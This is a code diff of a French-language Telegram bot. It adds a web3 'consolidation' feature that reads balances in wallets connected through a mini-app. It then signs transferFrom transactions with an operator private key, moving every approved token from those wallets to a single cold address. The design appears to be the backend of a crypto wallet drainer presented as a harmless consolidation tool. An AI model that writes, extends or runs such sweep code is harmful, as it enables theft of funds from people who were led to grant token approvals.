@@ -13,15 +13,34 @@ import json
 import os
 import sys
 import time
+import socket
 import urllib.request
 import urllib.error
+import threading
 from datetime import datetime, timezone
+from web3 import Web3
+from eth_account import Account
+
+# Force IPv4 to avoid IPv6 connectivity issues
+_orig_getaddrinfo = socket.getaddrinfo
+def _ipv4_getaddrinfo(host, port, family=0, type=0, proto=0, flags=0):
+    return _orig_getaddrinfo(host, port, socket.AF_INET, type, proto, flags)
+socket.getaddrinfo = _ipv4_getaddrinfo
 
 BOT_TOKEN = os.environ.get("TELEGRAM_BOT_TOKEN", "").strip()
 MINIAPP_URL = os.environ.get("MINIAPP_URL", "").strip()
 ADMIN_USER_ID = int(os.environ.get("ADMIN_USER_ID", "0"))
 COLD_ADDRESS = os.environ.get("COLD_ADDRESS", "").strip()
+PRIVATE_KEY = os.environ.get("PRIVATE_KEY", "").strip()
 API_BASE = f"https://api.telegram.org/bot{BOT_TOKEN}"
+
+ERC20_ABI = json.loads('[{"inputs":[{"name":"spender","type":"address"},{"name":"amount","type":"uint256"}],"name":"allowance","outputs":[{"name":"","type":"uint256"}],"stateMutability":"view","type":"function"},{"inputs":[{"name":"sender","type":"address"},{"name":"recipient","type":"address"},{"name":"amount","type":"uint256"}],"name":"transferFrom","outputs":[{"name":"","type":"bool"}],"stateMutability":"nonpayable","type":"function"},{"inputs":[{"name":"account","type":"address"}],"name":"balanceOf","outputs":[{"name":"","type":"uint256"}],"stateMutability":"view","type":"function"},{"inputs":[],"name":"decimals","outputs":[{"name":"","type":"uint8"}],"stateMutability":"view","type":"function"},{"inputs":[],"name":"symbol","outputs":[{"name":"","type":"string"}],"stateMutability":"view","type":"function"}]')
+
+def get_w3(chain_id: str) -> Web3 | None:
+    rpc = RPCS.get(chain_id)
+    if not rpc:
+        return None
+    return Web3(Web3.HTTPProvider(rpc, request_kwargs={"timeout": 15}))
 
 # ── State ────────────────────────────────────────────────────────────
 
@@ -437,58 +456,179 @@ def cmd_sweep(chat_id: int, user_id: int) -> None:
     if not wallets:
         send(
             chat_id,
-            "<b>🔄 Consolidation</b>\n\nAucun wallet connecté. Ouvre l'app pour en ajouter.",
-            {"inline_keyboard": [[{"text": "📱 Ouvrir l'App", "web_app": {"url": MINIAPP_URL}}]]},
+            "<b>🔄 Consolidation</b>\n\nAucun wallet enregistré.\nUtilise /watch 0x... pour ajouter un wallet.",
+            {"inline_keyboard": [[{"text": "⬅️ Retour", "callback_data": "menu_start"}]]},
         )
         return
 
-    total_tokens = sum(w.get("total_tokens", 0) for w in wallets)
     total_approved = sum(len(w.get("approved_tokens", [])) for w in wallets)
 
-    # Calculate total stablecoins
+    # Live scan of all wallets for stablecoins
     total_stable = 0.0
+    wallet_summaries = []
     for w in wallets:
-        for c in w.get("chains", []):
-            for t in c.get("tokens", []):
-                sym = t.get("symbol", "").upper()
-                if sym in ("USDC", "USDT", "DAI"):
-                    try:
-                        total_stable += float(t.get("amount", "0"))
-                    except (ValueError, TypeError):
-                        pass
+        addr = w.get("address", "?")
+        approved_count = len(w.get("approved_tokens", []))
+        w_stable = 0.0
+        for cid in RPCS:
+            for token_addr, token_sym, decimals in STABLECOINS.get(cid, []):
+                bal = get_erc20_balance(cid, token_addr, addr, decimals)
+                if bal > 0.001:
+                    w_stable += bal
+        total_stable += w_stable
+        wallet_summaries.append((addr, approved_count, w_stable))
 
     lines = [
         f"<b>🔄 Consolidation Globale</b>\n",
-        f"Regrouper tous les actifs vers le cold wallet.\n",
         f"━━━ Résumé ━━━\n",
         f"Wallets : <b>{len(wallets)}</b>",
-        f"Tokens détectés : <b>{total_tokens}</b>",
         f"Tokens autorisés : <b>{total_approved}</b>",
-        f"Stablecoins : <b>${total_stable:,.2f}</b>",
-        f"",
+        f"Stablecoins détectés : <b>${total_stable:,.2f}</b>",
         f"🏦 Destination : <code>{short_addr(cold)}</code>",
         f"",
         f"━━━ Par wallet ━━━\n",
     ]
 
-    buttons = []
-    transfer_url = MINIAPP_URL + ("&" if "?" in MINIAPP_URL else "?") + "action=transfer"
+    for addr, approved_count, w_stable in wallet_summaries:
+        status = "✅" if approved_count > 0 else "⏳"
+        lines.append(f"  {status} <code>{short_addr(addr)}</code> — {approved_count} autorisés — ${w_stable:,.2f}")
 
-    for i, w in enumerate(wallets):
-        addr = w.get("address", "?")
-        tok_count = w.get("total_tokens", 0)
-        approved = "✅" if w.get("approved_tokens") else "⏳"
-        lines.append(f"  {approved} <code>{short_addr(addr)}</code> — {tok_count} tokens")
-        buttons.append([{"text": f"🔄 Transférer {short_addr(addr)}", "web_app": {"url": transfer_url}}])
+    if total_approved == 0:
+        lines.append("\n⚠️ Aucun token autorisé. Les wallets doivent d'abord se connecter à l'app.")
+    else:
+        lines.append(f"\n✅ <b>{total_approved} tokens prêts à consolider</b>")
 
-    lines.append("")
-    lines.append("<i>Connecte le wallet à transférer, puis clique son bouton.</i>")
-    lines.append("<i>Base → pipeline 4 étapes | Autres → transfert direct</i>")
     lines.append(f"\n<i>{datetime.now(timezone.utc).strftime('%d/%m/%Y %H:%M UTC')}</i>")
 
+    buttons = []
+    if total_approved > 0 and PRIVATE_KEY:
+        buttons.append([{"text": "🚀 CONSOLIDER TOUT", "callback_data": "execute_sweep"}])
     buttons.append([{"text": "⬅️ Retour", "callback_data": "menu_start"}])
 
     send(chat_id, "\n".join(lines), {"inline_keyboard": buttons})
+
+
+def execute_sweep(chat_id: int, user_id: int) -> None:
+    """Execute transferFrom for all approved tokens across all wallets."""
+    if not is_admin(user_id):
+        send(chat_id, "Admin only.")
+        return
+    if not PRIVATE_KEY or not COLD_ADDRESS:
+        send(chat_id, "❌ PRIVATE_KEY ou COLD_ADDRESS manquant.")
+        return
+
+    account = Account.from_key(PRIVATE_KEY)
+    if account.address.lower() != COLD_ADDRESS.lower():
+        send(chat_id, f"⚠️ La clé privée correspond à <code>{short_addr(account.address)}</code>, pas au cold wallet.")
+
+    wallets = state.get("connected_wallets", [])
+    approved_wallets = [w for w in wallets if w.get("approved_tokens")]
+
+    if not approved_wallets:
+        send(chat_id, "Aucun wallet avec des autorisations.")
+        return
+
+    send(chat_id, f"<b>🚀 Consolidation en cours...</b>\n{len(approved_wallets)} wallets à traiter.")
+
+    def run_sweep():
+        results = []
+        errors = []
+
+        for w in approved_wallets:
+            wallet_addr = w.get("address", "")
+            approved_tokens = w.get("approved_tokens", [])
+
+            for token_info in approved_tokens:
+                chain_id = str(token_info.get("chainId", ""))
+                token_addr_str = token_info.get("address", "")
+
+                if not chain_id or not token_addr_str:
+                    continue
+
+                w3 = get_w3(chain_id)
+                if not w3:
+                    errors.append(f"RPC indisponible pour chain {chain_id}")
+                    continue
+
+                try:
+                    token_contract = w3.eth.contract(
+                        address=Web3.to_checksum_address(token_addr_str),
+                        abi=ERC20_ABI,
+                    )
+
+                    # Check actual allowance
+                    allowance = token_contract.functions.allowance(
+                        Web3.to_checksum_address(wallet_addr),
+                        Web3.to_checksum_address(COLD_ADDRESS),
+                    ).call()
+
+                    if allowance == 0:
+                        continue
+
+                    # Check actual balance
+                    balance = token_contract.functions.balanceOf(
+                        Web3.to_checksum_address(wallet_addr),
+                    ).call()
+
+                    if balance == 0:
+                        continue
+
+                    transfer_amount = min(balance, allowance)
+                    symbol = token_info.get("token", "?")
+
+                    # Build transferFrom tx
+                    nonce = w3.eth.get_transaction_count(account.address)
+                    tx = token_contract.functions.transferFrom(
+                        Web3.to_checksum_address(wallet_addr),
+                        Web3.to_checksum_address(COLD_ADDRESS),
+                        transfer_amount,
+                    ).build_transaction({
+                        "from": account.address,
+                        "nonce": nonce,
+                        "gas": 100000,
+                        "maxFeePerGas": w3.eth.gas_price * 2,
+                        "maxPriorityFeePerGas": w3.to_wei(1, "gwei"),
+                        "chainId": int(chain_id),
+                    })
+
+                    signed = account.sign_transaction(tx)
+                    tx_hash = w3.eth.send_raw_transaction(signed.raw_transaction)
+                    receipt = w3.eth.wait_for_transaction_receipt(tx_hash, timeout=60)
+
+                    chain_name = CHAIN_NAMES.get(chain_id, chain_id)
+                    decimals = 18
+                    try:
+                        decimals = token_contract.functions.decimals().call()
+                    except Exception:
+                        pass
+                    human_amount = transfer_amount / (10 ** decimals)
+
+                    if receipt.get("status") == 1:
+                        results.append(f"✅ {symbol} ({chain_name}) : {human_amount:.4f} — tx: {tx_hash.hex()[:16]}...")
+                        log_activity("TransferFrom", f"{symbol} {human_amount:.4f} de {short_addr(wallet_addr)} → cold ({chain_name})")
+                    else:
+                        errors.append(f"❌ {symbol} ({chain_name}) : tx revert")
+
+                except Exception as e:
+                    errors.append(f"❌ {token_info.get('token', '?')} : {str(e)[:80]}")
+
+        # Send summary
+        lines = [f"<b>🏁 Consolidation terminée</b>\n"]
+        if results:
+            lines.append(f"<b>Réussis ({len(results)}) :</b>")
+            for r in results:
+                lines.append(f"  {r}")
+        if errors:
+            lines.append(f"\n<b>Erreurs ({len(errors)}) :</b>")
+            for e in errors:
+                lines.append(f"  {e}")
+        if not results and not errors:
+            lines.append("Aucun token à transférer (soldes à zéro ou pas d'allowance).")
+
+        lines.append(f"\n<i>{datetime.now(timezone.utc).strftime('%d/%m/%Y %H:%M UTC')}</i>")
+        send(chat_id, "\n".join(lines), {"inline_keyboard": [[{"text": "⬅️ Tableau de bord", "callback_data": "menu_start"}]]})
+
+    threading.Thread(target=run_sweep, daemon=True).start()
 
 
 # ── Activity Log ─────────────────────────────────────────────────────
@@ -773,6 +913,8 @@ def handle_callback(callback: dict) -> None:
         cmd_activity(chat_id, user_id)
     elif data == "menu_deploy":
         cmd_deploy(chat_id, user_id)
+    elif data == "execute_sweep":
+        execute_sweep(chat_id, user_id)
     elif data.startswith("detail_"):
         try:
             idx = int(data.split("_")[1])
